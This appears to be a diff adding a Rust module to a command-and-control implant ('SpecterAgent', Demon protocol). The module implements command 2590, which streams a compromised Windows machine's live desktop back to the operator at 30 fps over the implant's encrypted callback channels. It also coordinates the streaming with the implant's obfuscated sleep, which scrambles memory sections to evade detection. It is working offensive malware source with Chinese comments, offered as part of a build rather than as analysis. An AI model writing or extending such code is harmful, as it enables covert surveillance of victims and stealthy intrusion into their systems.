@@ -1,0 +1,271 @@
+//! 2590 屏幕流命令与推流节拍（S11）。
+//!
+//! 分工：
+//! - [`crate::screen::stream`] 只把桌面变成 `ScreenFrame`；
+//! - 本模块决定「什么时候推、用哪条回调通道发、怎么停」。
+//!
+//! 推流期间**不走混淆睡眠**。Cronos 系列会在睡眠窗口里 XOR `.rdata`，
+//! 而主循环此时仍在调 DXGI / Media Foundation；这些库会读全局字符串和
+//! COM 表，读到被打乱的数据会直接崩。实时桌面与长时间混淆睡眠天然互斥，
+//! 这里改为 33 ms 切片普通睡眠，保证 30 fps 节拍。
+//!
+//! 睡眠切片只负责「按时推帧」，不额外拉取任务；停止命令最迟在下一轮
+//! `get_job` 被处理，延迟上限等于配置的 sleep 间隔。
+
+use std::time::{Duration, Instant};
+
+use red_cell_common::demon::DemonCommand;
+use tracing::{info, warn};
+
+use super::SpecterAgent;
+
+/// 推流使用的回调通道。
+///
+/// legacy 与 ECDH 会话的发送函数不同，但 2590 帧格式完全一致；
+/// 用枚举把差异收在发送点，避免两套推流代码漂移。
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(super) enum ScreenTransport {
+    /// 旧版 Demon AES-CTR 回调（`send_callback_raw`）。
+    Legacy,
+    /// ECDH 会话包（`ecdh_send_raw_callback`）。
+    Ecdh,
+}
+
+/// 2590 载荷首字节：启动推流。
+const SCREEN_ACTION_START: u8 = 1;
+
+/// 2590 载荷首字节：停止推流。
+const SCREEN_ACTION_STOP: u8 = 0;
+
+/// 推流切片长度，单位毫秒。
+///
+/// 33 ms ≈ 30 fps；与编码器默认帧率对齐，避免一觉睡过两个采集周期。
+const STREAM_SLICE_MS: u64 = 33;
+
+/// 连续失败多少次后自动停流。
+///
+/// 按 33 ms 一拍计算，约 1 秒仍无恢复就停：继续重试只会刷日志、烧 CPU。
+const MAX_CONSECUTIVE_SCREEN_FAILURES: u32 = 30;
+
+/// 2590 载荷解析后的动作。
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ScreenAction {
+    /// 启动推流。
+    Start,
+    /// 停止推流。
+    Stop,
+    /// 首字节缺失或不认识，整包忽略。
+    Ignore,
+}
+
+/// 只读载荷首字节判断动作，其余字节保留给未来参数（码率、帧率等）。
+fn parse_screen_action(payload: &[u8]) -> ScreenAction {
+    match payload.first().copied() {
+        Some(SCREEN_ACTION_START) => ScreenAction::Start,
+        Some(SCREEN_ACTION_STOP) => ScreenAction::Stop,
+        _ => ScreenAction::Ignore,
+    }
+}
+
+#[cfg(windows)]
+use crate::screen::ScreenStreamer;
+
+#[cfg(windows)]
+impl SpecterAgent {
+    /// 处理 2590 任务包；返回 `true` 表示该包已被本模块消费。
+    ///
+    /// 调用方必须在 `dispatch()` 之前调用：dispatch 不认识 2590，会回一个
+    /// 「未知命令」错误，把这条控制命令当成失败。
+    pub(super) fn handle_screen_command(
+        &mut self,
+        command_id: u32,
+        request_id: u32,
+        payload: &[u8],
+    ) -> bool {
+        if command_id != u32::from(DemonCommand::CommandScreenStream) {
+            return false;
+        }
+        match parse_screen_action(payload) {
+            ScreenAction::Start => self.start_screen_stream(request_id),
+            ScreenAction::Stop => self.stop_screen_stream(),
+            ScreenAction::Ignore => warn!(
+                payload_len = payload.len(),
+                "屏幕流命令缺少有效动作字节（1=启动，0=停止），已忽略"
+            ),
+        }
+        true
+    }
+
+    /// 创建推流管道。重复启动只记一条日志，不重建编码器。
+    fn start_screen_stream(&mut self, request_id: u32) {
+        if self.screen_stream.is_some() {
+            info!(request_id, "屏幕流已在运行，忽略重复启动");
+            return;
+        }
+
+        match ScreenStreamer::new() {
+            Ok(streamer) => {
+                info!(
+                    request_id,
+                    width = streamer.width(),
+                    height = streamer.height(),
+                    hardware = streamer.is_hardware(),
+                    encoder = streamer.encoder_name(),
+                    "屏幕流已启动"
+                );
+                self.screen_stream = Some(streamer);
+                self.screen_request_id = request_id;
+                self.screen_error_streak = 0;
+            }
+            Err(error) => {
+                warn!(request_id, %error, "屏幕流启动失败（采集器/编码器不可用）");
+            }
+        }
+    }
+
+    /// 丢弃推流管道。DXGI/MF 对象随 `drop` 释放，不需要额外清理步骤。
+    fn stop_screen_stream(&mut self) {
+        if self.screen_stream.take().is_some() {
+            info!(request_id = self.screen_request_id, "屏幕流已停止");
+        }
+        self.screen_request_id = 0;
+        self.screen_error_streak = 0;
+    }
+
+    /// 推进一拍采集/编码，并把产出的帧全部发出去。
+    ///
+    /// 没有新画面时 `pump()` 返回空列表，这是正常情况，不计失败。
+    pub(super) async fn pump_and_send_screen(&mut self, transport: ScreenTransport) {
+        let pump_result = match self.screen_stream.as_mut() {
+            Some(streamer) => streamer.pump(),
+            None => return,
+        };
+
+        let frames = match pump_result {
+            Ok(frames) => frames,
+            Err(error) => {
+                self.record_screen_failure(&format!("编码管道失败：{error}"));
+                return;
+            }
+        };
+
+        for frame in frames {
+            let payload = match frame.encode() {
+                Ok(payload) => payload,
+                Err(error) => {
+                    // 编码失败只丢这一帧：帧序号继续走，接收端按序号差值补关键帧。
+                    warn!(frame_seq = frame.frame_seq, %error, "屏幕帧编码失败，丢弃该帧");
+                    continue;
+                }
+            };
+            if !self.send_screen_payload(transport, &payload).await {
+                self.record_screen_failure("屏幕帧发送失败");
+                return;
+            }
+        }
+
+        // 一整拍（含发送）都成功才清零，防止「偶尔成功一帧」掩盖持续故障。
+        self.screen_error_streak = 0;
+    }
+
+    /// 按会话类型发送一帧；返回是否成功。
+    async fn send_screen_payload(&mut self, transport: ScreenTransport, payload: &[u8]) -> bool {
+        let command_id = u32::from(DemonCommand::CommandScreenStream);
+        let request_id = self.screen_request_id;
+        let result = match transport {
+            ScreenTransport::Legacy => {
+                self.send_callback_raw(command_id, request_id, payload).await.map(|_| ())
+            }
+            ScreenTransport::Ecdh => {
+                self.ecdh_send_raw_callback(command_id, request_id, payload).await
+            }
+        };
+
+        match result {
+            Ok(()) => true,
+            Err(error) => {
+                warn!(bytes = payload.len(), %error, "屏幕帧发送失败");
+                false
+            }
+        }
+    }
+
+    /// 记录一次失败；达到阈值就停流，避免无限重试。
+    fn record_screen_failure(&mut self, reason: &str) {
+        self.screen_error_streak = self.screen_error_streak.saturating_add(1);
+        if self.screen_error_streak >= MAX_CONSECUTIVE_SCREEN_FAILURES {
+            warn!(reason, failures = self.screen_error_streak, "屏幕流连续失败，自动停止推流");
+            self.stop_screen_stream();
+        } else {
+            warn!(reason, failures = self.screen_error_streak, "屏幕流本次失败，下一拍重试");
+        }
+    }
+
+    /// 睡眠 `delay_ms`：未推流时保持原混淆睡眠，推流时切成 33 ms 节拍推帧。
+    pub(super) async fn sleep_with_stream(&mut self, delay_ms: u64, transport: ScreenTransport) {
+        if self.screen_stream.is_none() {
+            crate::sleep_obf::obfuscated_sleep(delay_ms, self.config.sleep_technique).await;
+            return;
+        }
+
+        let deadline = Instant::now() + Duration::from_millis(delay_ms);
+        loop {
+            let now = Instant::now();
+            if now >= deadline {
+                break;
+            }
+            let remaining = deadline.saturating_duration_since(now);
+            tokio::time::sleep(remaining.min(Duration::from_millis(STREAM_SLICE_MS))).await;
+            self.pump_and_send_screen(transport).await;
+
+            if self.screen_stream.is_none() {
+                // 推流已因故障或停止命令关闭；剩余睡眠仍要补满，维持心跳节拍。
+                let now = Instant::now();
+                if now < deadline {
+                    tokio::time::sleep(deadline - now).await;
+                }
+                break;
+            }
+        }
+    }
+}
+
+#[cfg(not(windows))]
+impl SpecterAgent {
+    /// 非 Windows 构建没有 DXGI/MF，2590 一律不认领（交给 dispatch 报不支持）。
+    pub(super) fn handle_screen_command(
+        &mut self,
+        _command_id: u32,
+        _request_id: u32,
+        _payload: &[u8],
+    ) -> bool {
+        false
+    }
+
+    /// 非 Windows 构建退化为普通混淆睡眠。
+    pub(super) async fn sleep_with_stream(&mut self, delay_ms: u64, _transport: ScreenTransport) {
+        crate::sleep_obf::obfuscated_sleep(delay_ms, self.config.sleep_technique).await;
+    }
+
+    /// 非 Windows 构建没有推流管道，空实现。
+    pub(super) async fn pump_and_send_screen(&mut self, _transport: ScreenTransport) {}
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn parses_start_and_stop_actions() {
+        assert_eq!(parse_screen_action(&[SCREEN_ACTION_START]), ScreenAction::Start);
+        assert_eq!(parse_screen_action(&[SCREEN_ACTION_STOP]), ScreenAction::Stop);
+    }
+
+    #[test]
+    fn ignores_empty_or_unknown_action_bytes() {
+        assert_eq!(parse_screen_action(&[]), ScreenAction::Ignore);
+        assert_eq!(parse_screen_action(&[2]), ScreenAction::Ignore);
+        // 首字节决定动作，后续参数不影响解析结果。
+        assert_eq!(parse_screen_action(&[SCREEN_ACTION_START, 9, 9]), ScreenAction::Start);
+    }
+}
